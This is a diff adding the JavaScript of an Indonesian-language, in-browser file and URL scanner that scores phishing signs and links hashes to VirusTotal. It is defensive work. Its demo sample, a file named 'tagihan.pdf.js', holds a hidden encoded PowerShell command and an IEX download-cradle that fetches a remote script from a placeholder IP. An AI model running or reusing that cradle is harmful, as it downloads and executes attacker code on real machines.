+function finish(file,f,h256,h1,label){
+  const score=f.reduce((a,x)=>a+SEV[x.sev].p,0);
+  const verdict=score>=50?'bad':score>=15?'warn':'ok';
+  return{title:file.name,meta:fmt(file.size)+' · '+label,f,verdict,h256,h1};
+}
+
+/* ---------- analisis URL ---------- */
+function analyzeURL(raw){
+  const f=[];const add=(sev,t,d)=>f.push({sev,t,d});
+  let s=raw.trim();
+  if(!s)return null;
+  if(!/^[a-z][a-z0-9+.-]*:\/\//i.test(s))s='https://'+s;
+  let u;try{u=new URL(s);}catch(e){return{error:'Alamat tidak dikenali sebagai URL. Periksa ejaannya.'};}
+  const host=u.hostname.toLowerCase();const labels=host.split('.');
+  const two=['co.id','or.id','go.id','ac.id','web.id','my.id','sch.id','com.au','co.uk','com.sg','com.my'];
+  const reg=two.some(t=>host.endsWith('.'+t))?labels.slice(-3):labels.slice(-2);
+  const regLabel=reg[0];
+  if(u.protocol==='http:')add('low','Tidak terenkripsi (http)','Data yang Anda kirim ke situs ini bisa dibaca di jalur jaringan.');
+  if(/^\d{1,3}(\.\d{1,3}){3}$/.test(host)||host.startsWith('['))add('medium','Memakai alamat IP, bukan nama domain','Layanan resmi hampir selalu memakai nama domain.');
+  if(host.includes('xn--'))add('medium','Domain punycode','Karakter non-Latin bisa dipakai untuk meniru domain lain yang tampak serupa.');
+  if(u.username||u.password)add('medium','Ada nama pengguna di dalam alamat','Format user@situs sering dipakai agar alamat palsu tampak seperti situs asli.');
+  const brands=['paypal','google','bca','bri','mandiri','bni','dana','ovo','gopay','shopee','tokopedia','facebook','instagram','whatsapp','microsoft','apple','netflix','tiktok','lazada','binance','telkomsel'];
+  const hit=brands.find(b=>host.includes(b)&&regLabel!==b);
+  if(hit)add('medium','Domain meniru merek "'+hit+'"','Nama merek muncul di alamat, tetapi domain induknya adalah '+reg.join('.')+'.');
+  if(/login|verify|verifikasi|secure|update|account|akun|wallet|signin|confirm|konfirmasi|bonus|gratis|hadiah|slot|gacor|judi/.test(host))add('medium','Kata pancingan di nama domain','Domain memuat kata seperti login, verifikasi, bonus, atau slot.');
+  else if(/login|verify|verifikasi|signin|password|otp|konfirmasi|akun|account/.test(u.pathname.toLowerCase()))add('low','Kata sensitif di jalur alamat','Halaman meminta login atau verifikasi. Pastikan domainnya benar.');
+  if(labels.length>4)add('low','Terlalu banyak subdomain','Ada '+labels.length+' bagian pada nama host. Penipu menumpuk subdomain agar merek asli tampak di depan.');
+  if((host.match(/-/g)||[]).length>3)add('low','Banyak tanda hubung di domain','Pola umum domain sekali pakai.');
+  if(['bit.ly','tinyurl.com','t.co','goo.gl','is.gd','cutt.ly','rebrand.ly','s.id','shorturl.at','ow.ly','tiny.cc'].includes(host))add('low','Tautan pendek','Tujuan akhirnya tersembunyi. Buka lewat pratinjau layanan pemendeknya.');
+  if(/\.(zip|mov|xyz|top|tk|ml|ga|cf|gq|click|work|loan|icu|buzz|rest|cyou)$/.test(host))add('low','Akhiran domain yang sering disalahgunakan','Akhiran .'+labels[labels.length-1]+' murah dan banyak dipakai untuk situs penipuan.');
+  const fx=u.pathname.match(/\.(exe|apk|scr|bat|msi|jar|vbs|ps1|iso|zip|rar)$/i);
+  if(fx)add(/zip|rar|iso/i.test(fx[1])?'low':'medium','Alamat langsung menuju file .'+fx[1].toLowerCase(),'Mengunduh file dari tautan seperti ini berisiko jika sumbernya tidak Anda kenal.');
+  if(u.port&&!['80','443'].includes(u.port))add('low','Port tidak lazim ('+u.port+')','Situs biasa memakai port standar.');
+  if((u.href.match(/%[0-9a-f]{2}/gi)||[]).length>5)add('low','Banyak karakter ter-encode','Dipakai untuk menyamarkan isi alamat.');
+  if(u.href.length>120)add('low','Alamat sangat panjang','Panjang '+u.href.length+' karakter.');
+  const score=f.reduce((a,x)=>a+SEV[x.sev].p,0);
+  const verdict=score>=50?'bad':score>=15?'warn':'ok';
+  return{title:u.href,meta:'Domain induk: '+reg.join('.'),f,verdict,url:u.href};
+}
+
+/* ---------- tampilan ---------- */
+const VLABEL={ok:'Tidak ada indikasi',warn:'Mencurigakan',bad:'Berbahaya',wait:'Memindai…',unk:'Cek di VirusTotal'};
+function cardHTML(r){
+  const items=r.f.length?r.f.slice().sort((a,b)=>SEV[b.sev].p-SEV[a.sev].p).map(x=>
+    '<li><div class="sev '+x.sev+'">'+SEV[x.sev].n+'</div><div><b>'+esc(x.t)+'</b><span>'+esc(x.d)+'</span></div></li>').join('')
+    :'<li><div class="sev">Info</div><div><b>Tidak ada indikasi ancaman</b><span>Tidak ada aturan yang cocok. Ini bukan jaminan aman.</span></div></li>';
+  let extra='';
+  if(r.h256){
+    extra='<div class="hashes">'
+     +'<div><em>SHA-256</em><code>'+r.h256+'</code><button class="mini" data-copy="'+r.h256+'" type="button">Salin</button><a class="mini" target="_blank" rel="noopener" href="https://www.virustotal.com/gui/search?query='+r.h256+'">Buka laporan VirusTotal</a></div>'
+     +'<div><em>SHA-1</em><code>'+r.h1+'</code><button class="mini" data-copy="'+r.h1+'" type="button">Salin</button></div></div>';
+  }
+  if(r.vt){
+    extra='<div class="ext"><a target="_blank" rel="noopener" href="'+r.vt+'">Buka laporan VirusTotal</a><button class="mini" data-copy="'+esc(r.title)+'" type="button">Salin hash</button></div>';
+  }
+  if(r.url){
+    extra='<div class="ext"><a target="_blank" rel="noopener" href="https://transparencyreport.google.com/safe-browsing/search?url='+encodeURIComponent(r.url)+'">Cek di Google Safe Browsing</a>'
+     +'<a target="_blank" rel="noopener" href="https://www.virustotal.com/gui/search?query='+encodeURIComponent(r.url)+'">Cek di VirusTotal</a></div>';
+  }
+  return '<div class="chead"><div><div class="cname">'+esc(r.title)+'</div><div class="cmeta">'+esc(r.meta)+'</div></div><span class="pill '+r.verdict+'">'+VLABEL[r.verdict]+'</span></div>'
+   +'<ul class="find">'+items+'</ul>'+extra;
+}
+
+const counts={all:0,ok:0,warn:0,bad:0};
+function bump(v){
+  counts.all++;if(v in counts)counts[v]++;
+  $('#tiles').hidden=false;
+  for(const k in counts)$('#n-'+k).textContent=counts[k];
+}
+async function scanMany(files){
+  for(const file of files){
+    const el=document.createElement('article');
+    el.className='card';
+    el.innerHTML='<div class="chead"><div><div class="cname">'+esc(file.name)+'</div><div class="cmeta">'+fmt(file.size)+'</div></div><span class="pill wait">'+VLABEL.wait+'</span></div>';
+    $('#results').prepend(el);
+    let r;
+    try{r=await scanFile(file);}
+    catch(e){r={title:file.name,meta:fmt(file.size),verdict:'warn',f:[{sev:'info',t:'File tidak bisa dibaca',d:'Browser gagal membaca file ini. Coba lagi atau pilih file lain.'}]};}
+    el.className='card '+r.verdict;
+    el.innerHTML=cardHTML(r);
+    bump(r.verdict);
+  }
+}
+
+/* ---------- event ---------- */
+const drop=$('#drop');
+$('#file').addEventListener('change',e=>{scanMany([...e.target.files]);e.target.value='';});
+['dragenter','dragover'].forEach(t=>drop.addEventListener(t,e=>{e.preventDefault();drop.classList.add('over');}));
+['dragleave','drop'].forEach(t=>drop.addEventListener(t,e=>{e.preventDefault();drop.classList.remove('over');}));
+drop.addEventListener('drop',e=>{scanMany([...e.dataTransfer.files]);});
+$('#demo-eicar').onclick=()=>{
+  const s='X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*';
+  scanMany([new File([s],'eicar.com.txt',{type:'text/plain'})]);
+};
+$('#demo-script').onclick=()=>{
+  const s='powershell.exe -nop -w hidden -enc SQBFAFgA\r\nIEX (New-Object Net.WebClient).DownloadString("http://203.0.113.5/a.ps1")\r\n';
+  scanMany([new File([s],'tagihan.pdf.js',{type:'text/plain'})]);
+};
+
+/* ---------- deteksi langsung ---------- */
+const KNOWN={'275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f':1,'3395856ce81f2b7382dee72602f798b642f14140':1,'44d88612fea8a8f36de82e1278abb02f':1};
+function analyzeHash(h){
+  const f=[];const algo={32:'MD5',40:'SHA-1',64:'SHA-256'}[h.length];
+  if(KNOWN[h])f.push({sev:'critical',t:'Hash file uji EICAR',d:'Ini hash file uji standar antivirus. Tidak berbahaya, tetapi semua antivirus akan menandainya.'});
+  if(h.length===64&&blocklist.has(h))f.push({sev:'critical',t:'Cocok dengan daftar hash terlarang Anda',d:'Hash ini ada di daftar yang Anda simpan.'});
+  if(!f.length)f.push({sev:'info',t:'Tidak ada di daftar lokal',d:'Pemindai ini tidak punya database reputasi online. Buka laporan VirusTotal untuk melihat hasil puluhan mesin antivirus.'});
+  return{title:h,meta:'Hash '+algo,f,verdict:f[0].sev==='critical'?'bad':'unk',vt:'https://www.virustotal.com/gui/search?query='+h};
+}
+let qTok=0;
+async function quick(raw){
+  const tok=++qTok,box=$('#quick'),v=raw.trim();
+  if(!v){box.innerHTML='';return;}
+  let r;
+  try{
+    if(/^([a-f0-9]{32}|[a-f0-9]{40}|[a-f0-9]{64})$/i.test(v))r=analyzeHash(v.toLowerCase());
+    else if(!/\s/.test(v)&&(/^[a-z][a-z0-9+.-]*:\/\//i.test(v)||/^[^\s\/]+\.[a-z]{2,}([\/:?#]|$)/i.test(v)))r=analyzeURL(v);
+    else if(v.length>=8){r=await scanFile(new File([v],'teks-tempelan.txt'));r.title='Teks yang ditempel';}
+    else{box.innerHTML='<p class="hint" style="margin:0">Tempel URL, domain, hash, atau isi skrip yang lebih panjang.</p>';return;}
+  }catch(e){r={error:'Gagal memeriksa isi yang ditempel.'};}
+  if(tok!==qTok)return;
+  if(!r||r.error){box.innerHTML='<div class="card warn"><b>'+esc((r&&r.error)||'Tidak ada hasil.')+'</b></div>';return;}
+  box.innerHTML='<article class="card '+r.verdict+'">'+cardHTML(r)+'</article>';
+}
+let qTimer;
+$('#quick-in').addEventListener('input',e=>{clearTimeout(qTimer);const v=e.target.value.slice(0,300000);qTimer=setTimeout(()=>quick(v),350);});
+document.addEventListener('paste',e=>{
+  const fl=[...((e.clipboardData&&e.clipboardData.files)||[])];
+  if(fl.length){e.preventDefault();scanMany(fl);return;}
+  const tag=e.target&&e.target.tagName;
+  if(tag==='INPUT'||tag==='TEXTAREA')return;
+  const t=e.clipboardData&&e.clipboardData.getData('text');
+  if(t){$('#quick-in').value=t.slice(0,300000);quick(t);}
+});
+document.addEventListener('click',e=>{
+  const b=e.target.closest('[data-copy]');
+  if(!b)return;
+  try{navigator.clipboard.writeText(b.dataset.copy).then(()=>{b.textContent='Tersalin';setTimeout(()=>b.textContent='Salin',1500);},()=>{});}catch(err){}
+});
+</script>
+</body>
+</html>
